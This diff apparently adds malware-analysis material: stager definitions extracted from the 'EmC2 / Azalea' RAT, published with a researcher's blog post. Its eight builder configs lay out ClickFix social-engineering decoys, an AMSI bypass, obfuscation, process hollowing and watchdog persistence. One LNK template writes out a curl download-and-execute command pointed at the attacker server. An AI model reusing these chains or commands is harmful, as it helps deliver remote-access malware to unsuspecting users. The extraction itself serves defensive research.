@@ -1,0 +1,723 @@
+# EmC2 / Azalea RAT - extracted stager definitions
+# Source: StagerDefinitions.* embedded resources in EmC2Client.dll
+#   (SHA-256 76d59d89e7d212b982e9d1a56e3262cfae6055e0b91af25d289856a327945566)
+# Extracted statically with ILSpy + a PE/.NET resource extractor. Nothing executed.
+# 8 stager families. serverUrl/{...Guid} placeholders are filled per build.
+# verificationTokenText is the ClickFix off-screen decoy. Companion to the post:
+#   https://muff-in.github.io/blog/emc2-ai-operated-rat-analysis/
+# ---------------------------------------------------------------------------
+
+# ======================================================================
+# winr_powershell.yaml
+# ======================================================================
+id: winr_powershell
+version: 1
+displayName: Win+R PowerShell
+description: PowerShell one-liner for the Windows Run dialog
+author: internal
+tags: [powershell, fileless, run-dialog]
+category: PowerShell
+group: Win+R
+icon: RunIcon
+parameters:
+  - id: useShortStage1
+    type: boolean
+    default: true
+    label: Use short stage 1 (irm)
+  - id: useConhost
+    type: boolean
+    default: false
+    label: Route PowerShell through conhost.exe
+  - id: hideWindow
+    type: boolean
+    default: true
+    label: Hide PowerShell window
+  - id: useFakeVerification
+    type: boolean
+    default: true
+    label: Enable progress indicator
+  - id: fakeActivityText
+    type: string
+    default: Validating Token
+    label: Activity text
+  - id: fakeStatusText
+    type: string
+    default: Processing
+    label: Status text
+  - id: enableProcessMonitoring
+    type: boolean
+    default: true
+    label: Enable process watchdog (auto-restart on crash)
+  - id: verificationTokenText
+    type: string
+    default: "Verification Token: **************************************"
+    label: Append after command
+
+chain:
+  type: three-stage
+  stages:
+    stage1:
+      template: StagerDefinitions.fragments.powershell.stage1.ps1
+      templateShort: StagerDefinitions.fragments.powershell.stage1_short.ps1
+      templateCondition: "parameter:useShortStage1"
+      placeholders:
+        URL_PART0: { source: "serverUrl/{amsiBypassGuid}", split: { headChars: 3 } }
+        URL_PART1: { source: "serverUrl/{amsiBypassGuid}", split: { tailFrom: 3 } }
+        URL: { source: "serverUrl/{amsiBypassGuid}" }
+      obfuscator: powershell-light
+      output: stage1
+    amsi:
+      template: StagerDefinitions.fragments.powershell.amsibypass.ps1
+      placeholders:
+        STAGE2_URL: { source: "serverUrl/{stage2Guid}" }
+        FAKE_PROGRESS_AMSI:
+          source: "fragment:StagerDefinitions.fragments.powershell.fake_progress_amsi.ps1"
+          condition: "parameter:useFakeVerification"
+      obfuscator: powershell-full
+      obfuscatorConfig:
+        variableRenaming: true
+        singleCharVars: true
+        stringSplitting:
+          chunkMin: 2
+          chunkMax: 3
+        commentNoise: true
+        preserveVariables: ["$_", "$true", "$false"]
+      output: amsi
+    stage2:
+      template: StagerDefinitions.fragments.powershell.stage2.ps1
+      placeholders:
+        BINARY_URL: { source: "serverUrl/{agentGuid}" }
+        WINDOW_HIDE_BLOCK:
+          source: "fragment:StagerDefinitions.fragments.powershell.window_hide.ps1"
+          condition: "parameter:hideWindow"
+        ENCRYPTION_BLOCK: { source: "generator:aesDecryptBlock" }
+        TRANSACTED_HOLLOW_BLOCK: { source: "fragment:StagerDefinitions.fragments.powershell.transactedhollow.ps1" }
+        DECOY_SCRIPT:
+          source: "generator:decoyScript"
+          condition: "parameter:decoyExtension"
+        FAKE_VERIFICATION_BLOCK:
+          source: "fragment:StagerDefinitions.fragments.powershell.fakeverification.ps1"
+          condition: "parameter:useFakeVerification"
+        MONITOR_BLOCK:
+          source: "fragment:StagerDefinitions.fragments.powershell.watchdog.ps1"
+          condition: "parameter:enableProcessMonitoring"
+      obfuscator: powershell-full
+      output: stage2
+
+output:
+  artifact:
+    type: command
+    template: "{psExe} -c \"{stage1}\" {decoyText}"
+    variables:
+      psExe:
+        source: "parameter:useConhost"
+        values:
+          true: conhost powershell
+          false: powershell
+        default: powershell
+      stage1:
+        source: "stage:stage1"
+      decoyText:
+        source: "parameter:verificationTokenText"
+        default: "Verification Token: **************************************"
+    extension: .txt
+    filenamePrefix: win_r
+    contentType: text/plain
+
+
+# ======================================================================
+# mshta_direct.yaml
+# ======================================================================
+id: mshta_direct
+version: 1
+displayName: MSHTA Direct
+description: MSHTA executing PowerShell via XMLHttpRequest stdin pipe
+author: internal
+tags: [powershell, mshta, fileless, run-dialog]
+category: PowerShell
+group: MSHTA
+icon: RunIcon
+parameters:
+  - id: useShortStage1
+    type: boolean
+    default: true
+    label: Use short stage 1 (irm)
+  - id: useConhost
+    type: boolean
+    default: false
+    label: Route PowerShell through conhost.exe
+  - id: hideWindow
+    type: boolean
+    default: true
+    label: Hide PowerShell window
+  - id: enableMshtaSleep
+    type: boolean
+    default: false
+    label: Enable execution delay
+  - id: mshtaSleepSeconds
+    type: int
+    default: 30
+    label: Delay seconds
+  - id: verificationTokenText
+    type: string
+    default: "Verification Token: **************************************"
+    label: Append after command
+
+chain:
+  type: three-stage
+  stages:
+    stage1:
+      template: StagerDefinitions.fragments.powershell.stage1.ps1
+      templateShort: StagerDefinitions.fragments.powershell.stage1_short.ps1
+      templateCondition: "parameter:useShortStage1"
+      placeholders:
+        URL_PART0: { source: "serverUrl/{amsiBypassGuid}", split: { headChars: 3 } }
+        URL_PART1: { source: "serverUrl/{amsiBypassGuid}", split: { tailFrom: 3 } }
+        URL: { source: "serverUrl/{amsiBypassGuid}" }
+      obfuscator: powershell-light
+      output: stage1
+    amsi:
+      template: StagerDefinitions.fragments.powershell.amsibypass.ps1
+      placeholders:
+        STAGE2_URL: { source: "serverUrl/{stage2Guid}" }
+      obfuscator: powershell-full
+      output: amsi
+    stage2:
+      template: StagerDefinitions.fragments.powershell.stage2.ps1
+      placeholders:
+        BINARY_URL: { source: "serverUrl/{agentGuid}" }
+        WINDOW_HIDE_BLOCK:
+          source: "fragment:StagerDefinitions.fragments.powershell.window_hide.ps1"
+          condition: "parameter:hideWindow"
+        ENCRYPTION_BLOCK: { source: "generator:aesDecryptBlock" }
+        TRANSACTED_HOLLOW_BLOCK: { source: "fragment:StagerDefinitions.fragments.powershell.transactedhollow.ps1" }
+        DECOY_SCRIPT:
+          source: "generator:decoyScript"
+          condition: "parameter:decoyExtension"
+        FAKE_VERIFICATION_BLOCK: { source: "literal:" }
+        MONITOR_BLOCK:
+          source: "fragment:StagerDefinitions.fragments.powershell.watchdog.ps1"
+          condition: "parameter:enableProcessMonitoring"
+      obfuscator: powershell-full
+      output: stage2
+
+htaWrapper:
+  template: StagerDefinitions.fragments.hta.cradle.hta
+  placeholders:
+    COMMAND_FROMCHARCODE:
+      source: "stage:stage1"
+      compose: "{psExe} -c \"{stage1}\""
+      transform: fromCharCode
+    psExe:
+      source: "parameter:useConhost"
+      values:
+        true: "cmd /c conhost powershell"
+        false: "cmd /c powershell"
+      default: "cmd /c powershell"
+
+output:
+  artifact:
+    type: command
+    template: "mshta {htaUrl} {junkArgs} {decoyText}"
+    variables:
+      htaUrl:
+        source: "serverUrl/{htaGuid}.hta"
+      junkArgs:
+        source: "generator:junkArgs"
+      decoyText:
+        source: "parameter:verificationTokenText"
+        default: "Verification Token: **************************************"
+    extension: .txt
+    filenamePrefix: win_r
+    contentType: text/plain
+
+
+# ======================================================================
+# mshta_scheduledtask_schtasks.yaml
+# ======================================================================
+id: mshta_scheduledtask_schtasks
+version: 1
+displayName: MSHTA Scheduled Task (schtasks.exe)
+description: MSHTA using schtasks.exe for scheduled task execution
+author: internal
+tags: [powershell, mshta, scheduled-task, run-dialog]
+category: PowerShell
+group: MSHTA
+icon: RunIcon
+extends: mshta_direct
+parameters:
+  - id: useShortStage1
+    type: boolean
+    default: true
+    label: Use short stage 1 (irm)
+  - id: useConhost
+    type: boolean
+    default: false
+    label: Route PowerShell through conhost.exe
+  - id: hideWindow
+    type: boolean
+    default: true
+    label: Hide PowerShell window
+  - id: enableMshtaSleep
+    type: boolean
+    default: false
+    label: Enable execution delay
+  - id: mshtaSleepSeconds
+    type: int
+    default: 30
+    label: Delay seconds
+  - id: verificationTokenText
+    type: string
+    default: "Verification Token: **************************************"
+    label: Append after command
+
+chain:
+  type: three-stage
+  stages:
+    stage1:
+      template: StagerDefinitions.fragments.powershell.stage1_short.ps1
+      placeholders:
+        URL: { source: "serverUrl/{amsiBypassGuid}" }
+      obfuscator: none
+      output: stage1
+    amsi:
+      template: StagerDefinitions.fragments.powershell.amsibypass.ps1
+      placeholders:
+        STAGE2_URL: { source: "serverUrl/{stage2Guid}" }
+      obfuscator: powershell-full
+      output: amsi
+    stage2:
+      template: StagerDefinitions.fragments.powershell.stage2.ps1
+      placeholders:
+        BINARY_URL: { source: "serverUrl/{agentGuid}" }
+        WINDOW_HIDE_BLOCK:
+          source: "fragment:StagerDefinitions.fragments.powershell.window_hide.ps1"
+          condition: "parameter:hideWindow"
+        ENCRYPTION_BLOCK: { source: "generator:aesDecryptBlock" }
+        TRANSACTED_HOLLOW_BLOCK: { source: "fragment:StagerDefinitions.fragments.powershell.transactedhollow.ps1" }
+        FAKE_VERIFICATION_BLOCK: { source: "literal:" }
+        MONITOR_BLOCK:
+          source: "fragment:StagerDefinitions.fragments.powershell.watchdog.ps1"
+          condition: "parameter:enableProcessMonitoring"
+      obfuscator: powershell-full
+      output: stage2
+
+htaWrapper:
+  template: StagerDefinitions.fragments.hta.scheduledtask.hta
+  placeholders:
+    COMMAND_FROMCHARCODE:
+      source: "stage:stage1"
+      compose: "cmd /c {stage1}"
+      transform: fromCharCode
+
+output:
+  artifact:
+    type: command
+    template: "mshta {htaUrl} {junkArgs} {decoyText}"
+    variables:
+      htaUrl:
+        source: "serverUrl/{htaGuid}.hta"
+      junkArgs:
+        source: "generator:junkArgs"
+      decoyText:
+        source: "parameter:verificationTokenText"
+        default: "Verification Token: **************************************"
+    extension: .txt
+    filenamePrefix: win_r
+    contentType: text/plain
+
+
+# ======================================================================
+# mshta_scheduledtask_cmdlets.yaml
+# ======================================================================
+id: mshta_scheduledtask_cmdlets
+version: 1
+displayName: MSHTA Scheduled Task (PowerShell cmdlets)
+description: MSHTA using PowerShell scheduled task cmdlets for execution
+author: internal
+tags: [powershell, mshta, scheduled-task, run-dialog]
+category: PowerShell
+group: MSHTA
+icon: RunIcon
+extends: mshta_direct
+parameters:
+  - id: useShortStage1
+    type: boolean
+    default: true
+    label: Use short stage 1 (irm)
+  - id: useConhost
+    type: boolean
+    default: false
+    label: Route PowerShell through conhost.exe
+  - id: hideWindow
+    type: boolean
+    default: true
+    label: Hide PowerShell window
+  - id: enableMshtaSleep
+    type: boolean
+    default: false
+    label: Enable execution delay
+  - id: mshtaSleepSeconds
+    type: int
+    default: 30
+    label: Delay seconds
+  - id: verificationTokenText
+    type: string
+    default: "Verification Token: **************************************"
+    label: Append after command
+
+chain:
+  type: three-stage
+  stages:
+    stage1:
+      template: StagerDefinitions.fragments.powershell.stage1_short.ps1
+      placeholders:
+        URL: { source: "serverUrl/{amsiBypassGuid}" }
+      obfuscator: none
+      output: stage1
+    amsi:
+      template: StagerDefinitions.fragments.powershell.amsibypass.ps1
+      placeholders:
+        STAGE2_URL: { source: "serverUrl/{stage2Guid}" }
+      obfuscator: powershell-full
+      output: amsi
+    stage2:
+      template: StagerDefinitions.fragments.powershell.stage2.ps1
+      placeholders:
+        BINARY_URL: { source: "serverUrl/{agentGuid}" }
+        WINDOW_HIDE_BLOCK:
+          source: "fragment:StagerDefinitions.fragments.powershell.window_hide.ps1"
+          condition: "parameter:hideWindow"
+        ENCRYPTION_BLOCK: { source: "generator:aesDecryptBlock" }
+        TRANSACTED_HOLLOW_BLOCK: { source: "fragment:StagerDefinitions.fragments.powershell.transactedhollow.ps1" }
+        FAKE_VERIFICATION_BLOCK: { source: "literal:" }
+        MONITOR_BLOCK:
+          source: "fragment:StagerDefinitions.fragments.powershell.watchdog.ps1"
+          condition: "parameter:enableProcessMonitoring"
+      obfuscator: powershell-full
+      output: stage2
+
+htaWrapper:
+  template: StagerDefinitions.fragments.hta.scheduledtask.hta
+  placeholders:
+    COMMAND_FROMCHARCODE:
+      source: "stage:stage1"
+      compose: "powershell -c \"{stage1}\""
+      transform: fromCharCode
+
+output:
+  artifact:
+    type: command
+    template: "mshta {htaUrl} {junkArgs} {decoyText}"
+    variables:
+      htaUrl:
+        source: "serverUrl/{htaGuid}.hta"
+      junkArgs:
+        source: "generator:junkArgs"
+      decoyText:
+        source: "parameter:verificationTokenText"
+        default: "Verification Token: **************************************"
+    extension: .txt
+    filenamePrefix: win_r
+    contentType: text/plain
+
+
+# ======================================================================
+# lnk_curl.yaml
+# ======================================================================
+id: lnk_curl
+version: 1
+displayName: LNK Curl Download
+description: LNK shortcut downloading agent binary via curl
+author: internal
+tags: [lnk, curl, download]
+category: LNK
+group: Curl
+icon: LnkIcon
+builder: lnk
+parameters: []
+
+output:
+  artifact:
+    type: lnk
+    curlTemplate: "/c curl {downloadUrl} {curlOpt} -o %temp%\\{tempName} & start /b %temp%\\{tempName}"
+    variables:
+      downloadUrl:
+        source: "serverUrl/{agentGuid}"
+      curlOpt:
+        source: "generator:curlOpt"
+      tempName:
+        source: "generator:randomFileName"
+    extension: .lnk
+    filenamePrefix: ""
+    contentType: application/lnk
+
+
+# ======================================================================
+# lnk_fileless.yaml
+# ======================================================================
+id: lnk_fileless
+version: 1
+displayName: LNK Fileless PowerShell
+description: LNK shortcut executing fileless PowerShell stager chain
+author: internal
+tags: [lnk, fileless, powershell]
+category: LNK
+group: Fileless
+icon: LnkIcon
+builder: lnk
+parameters:
+  - id: useShortStage1
+    type: boolean
+    default: true
+    label: Use short stage 1 (irm)
+  - id: useConhost
+    type: boolean
+    default: false
+    label: Route PowerShell through conhost.exe
+  - id: hideWindow
+    type: boolean
+    default: true
+    label: Hide PowerShell window
+  - id: enableProcessMonitoring
+    type: boolean
+    default: true
+    label: Enable process watchdog (auto-restart on crash)
+
+chain:
+  type: three-stage
+  stages:
+    stage1:
+      template: StagerDefinitions.fragments.powershell.stage1.ps1
+      templateShort: StagerDefinitions.fragments.powershell.stage1_short.ps1
+      templateCondition: "parameter:useShortStage1"
+      placeholders:
+        URL_PART0: { source: "serverUrl/{amsiBypassGuid}", split: { headChars: 3 } }
+        URL_PART1: { source: "serverUrl/{amsiBypassGuid}", split: { tailFrom: 3 } }
+        URL: { source: "serverUrl/{amsiBypassGuid}" }
+      obfuscator: powershell-light
+      output: stage1
+    amsi:
+      template: StagerDefinitions.fragments.powershell.amsibypass.ps1
+      placeholders:
+        STAGE2_URL: { source: "serverUrl/{stage2Guid}" }
+        FAKE_PROGRESS_AMSI: { source: "literal:" }
+      obfuscator: powershell-full
+      output: amsi
+    stage2:
+      template: StagerDefinitions.fragments.powershell.stage2.ps1
+      placeholders:
+        BINARY_URL: { source: "serverUrl/{agentGuid}" }
+        WINDOW_HIDE_BLOCK:
+          source: "fragment:StagerDefinitions.fragments.powershell.window_hide.ps1"
+          condition: "parameter:hideWindow"
+        ENCRYPTION_BLOCK: { source: "generator:aesDecryptBlock" }
+        TRANSACTED_HOLLOW_BLOCK: { source: "fragment:StagerDefinitions.fragments.powershell.transactedhollow.ps1" }
+        DECOY_SCRIPT:
+          source: "generator:decoyScript"
+          condition: "parameter:decoyExtension"
+        FAKE_VERIFICATION_BLOCK: { source: "literal:" }
+        MONITOR_BLOCK:
+          source: "fragment:StagerDefinitions.fragments.powershell.watchdog.ps1"
+          condition: "parameter:enableProcessMonitoring"
+      obfuscator: powershell-full
+      output: stage2
+
+output:
+  artifact:
+    type: lnk
+    commandTemplate: "-c \"{stage1}\""
+    variables:
+      stage1:
+        source: "stage:stage1"
+    extension: .lnk
+    filenamePrefix: ""
+    contentType: application/lnk
+
+
+# ======================================================================
+# vbs.yaml
+# ======================================================================
+id: vbs
+version: 1
+displayName: VBS
+description: VBScript file wrapping PowerShell stager chain
+author: internal
+tags: [powershell, vbs, script]
+category: Script
+group: VBS
+icon: ScriptIcon
+builder: vbs
+parameters:
+  - id: useShortStage1
+    type: boolean
+    default: true
+    label: Use short stage 1 (irm)
+  - id: useConhost
+    type: boolean
+    default: false
+    label: Route PowerShell through conhost.exe
+  - id: hideWindow
+    type: boolean
+    default: true
+    label: Hide PowerShell window
+  - id: enableProcessMonitoring
+    type: boolean
+    default: true
+    label: Enable process watchdog (auto-restart on crash)
+
+chain:
+  type: three-stage
+  stages:
+    stage1:
+      template: StagerDefinitions.fragments.powershell.stage1.ps1
+      templateShort: StagerDefinitions.fragments.powershell.stage1_short.ps1
+      templateCondition: "parameter:useShortStage1"
+      placeholders:
+        URL_PART0: { source: "serverUrl/{amsiBypassGuid}", split: { headChars: 3 } }
+        URL_PART1: { source: "serverUrl/{amsiBypassGuid}", split: { tailFrom: 3 } }
+        URL: { source: "serverUrl/{amsiBypassGuid}" }
+      obfuscator: powershell-light
+      output: stage1
+    amsi:
+      template: StagerDefinitions.fragments.powershell.amsibypass.ps1
+      placeholders:
+        STAGE2_URL: { source: "serverUrl/{stage2Guid}" }
+      obfuscator: powershell-full
+      output: amsi
+    stage2:
+      template: StagerDefinitions.fragments.powershell.stage2.ps1
+      placeholders:
+        BINARY_URL: { source: "serverUrl/{agentGuid}" }
+        WINDOW_HIDE_BLOCK:
+          source: "fragment:StagerDefinitions.fragments.powershell.window_hide.ps1"
+          condition: "parameter:hideWindow"
+        ENCRYPTION_BLOCK: { source: "generator:aesDecryptBlock" }
+        TRANSACTED_HOLLOW_BLOCK: { source: "fragment:StagerDefinitions.fragments.powershell.transactedhollow.ps1" }
+        FAKE_VERIFICATION_BLOCK: { source: "literal:" }
+        MONITOR_BLOCK:
+          source: "fragment:StagerDefinitions.fragments.powershell.watchdog.ps1"
+          condition: "parameter:enableProcessMonitoring"
+      obfuscator: powershell-full
+      output: stage2
+
+output:
+  artifact:
+    type: vbs
+    template: "fragment:StagerDefinitions.fragments.vbs.stager.vbs"
+    variables:
+      PS_EXE:
+        source: "parameter:useConhost"
+        values:
+          true: conhost powershell
+          false: powershell
+        default: powershell
+      STAGE1:
+        source: "stage:stage1"
+    extension: .vbs
+    filenamePrefix: agent
+    contentType: text/plain
+
+
+# ======================================================================
+# bat.yaml
+# ======================================================================
+id: bat
+version: 1
+displayName: BAT
+description: Batch file with PowerShell stager chain
+author: internal
+tags: [powershell, batch, script]
+category: Script
+group: Batch
+icon: ScriptIcon
+builder: bat
+parameters:
+  - id: extension
+    type: choice
+    default: .bat
+    label: File extension
+    options: [.bat, .cmd]
+  - id: useShortStage1
+    type: boolean
+    default: true
+    label: Use short stage 1 (irm)
+  - id: useConhost
+    type: boolean
+    default: false
+    label: Route PowerShell through conhost.exe
+  - id: hideWindow
+    type: boolean
+    default: true
+    label: Hide PowerShell window
+  - id: enableProcessMonitoring
+    type: boolean
+    default: true
+    label: Enable process watchdog (auto-restart on crash)
+  - id: verificationTokenText
+    type: string
+    default: "Verification Token: **************************************"
+    label: Append after command
+
+chain:
+  type: three-stage
+  stages:
+    stage1:
+      template: StagerDefinitions.fragments.powershell.stage1.ps1
+      templateShort: StagerDefinitions.fragments.powershell.stage1_short.ps1
+      templateCondition: "parameter:useShortStage1"
+      placeholders:
+        URL_PART0: { source: "serverUrl/{amsiBypassGuid}", split: { headChars: 3 } }
+        URL_PART1: { source: "serverUrl/{amsiBypassGuid}", split: { tailFrom: 3 } }
+        URL: { source: "serverUrl/{amsiBypassGuid}" }
+      obfuscator: powershell-light
+      output: stage1
+    amsi:
+      template: StagerDefinitions.fragments.powershell.amsibypass.ps1
+      placeholders:
+        STAGE2_URL: { source: "serverUrl/{stage2Guid}" }
+        FAKE_PROGRESS_AMSI: { source: "literal:" }
+      obfuscator: powershell-full
+      output: amsi
+    stage2:
+      template: StagerDefinitions.fragments.powershell.stage2.ps1
+      placeholders:
+        BINARY_URL: { source: "serverUrl/{agentGuid}" }
+        WINDOW_HIDE_BLOCK:
+          source: "fragment:StagerDefinitions.fragments.powershell.window_hide.ps1"
+          condition: "parameter:hideWindow"
+        ENCRYPTION_BLOCK: { source: "generator:aesDecryptBlock" }
+        TRANSACTED_HOLLOW_BLOCK: { source: "fragment:StagerDefinitions.fragments.powershell.transactedhollow.ps1" }
+        DECOY_SCRIPT:
+          source: "generator:decoyScript"
+          condition: "parameter:decoyExtension"
+        FAKE_VERIFICATION_BLOCK: { source: "literal:" }
+        MONITOR_BLOCK:
+          source: "fragment:StagerDefinitions.fragments.powershell.watchdog.ps1"
+          condition: "parameter:enableProcessMonitoring"
+      obfuscator: powershell-full
+      output: stage2
+
+output:
+  artifact:
+    type: bat
+    template: "@echo off\r\n{psExe} -c \"{stage1}\" {decoyText}"
+    variables:
+      psExe:
+        source: "parameter:useConhost"
+        values:
+          true: conhost powershell
+          false: powershell
+        default: powershell
+      stage1:
+        source: "stage:stage1"
+      decoyText:
+        source: "parameter:verificationTokenText"
+        default: ""
+    extension: .bat
+    filenamePrefix: agent
+    contentType: text/plain
+    prefix:
+      .cmd: ""
+      .bat: ""
+
